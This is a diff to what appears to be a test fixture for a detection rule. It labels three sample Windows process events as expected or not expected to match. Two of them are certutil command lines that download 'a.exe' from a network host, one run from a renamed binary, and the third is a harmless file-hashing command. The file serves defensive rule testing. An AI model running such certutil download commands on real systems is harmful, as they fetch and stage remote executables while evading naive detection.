@@ -32,9 +32,9 @@ tags:
 ```
 ```json events
 [
-  {"Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "CommandLine": "certutil -urlcache -f http://10.0.0.5/a.exe a.exe"},
-  {"Image": "C:\\Users\\Public\\cu.exe", "OriginalFileName": "CertUtil.exe", "CommandLine": "cu /urlcache /f http://10.0.0.5/a.exe"},
-  {"Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "CommandLine": "certutil -hashfile setup.msi SHA256"}
+  {"_expect": true, "_note": "download", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "CommandLine": "certutil -urlcache -f http://10.0.0.5/a.exe a.exe"},
+  {"_expect": true, "_note": "renamed copy", "Image": "C:\\Users\\Public\\cu.exe", "OriginalFileName": "CertUtil.exe", "CommandLine": "cu /urlcache /f http://10.0.0.5/a.exe"},
+  {"_expect": false, "_note": "hashing a file", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "CommandLine": "certutil -hashfile setup.msi SHA256"}
 ]
 ```
 
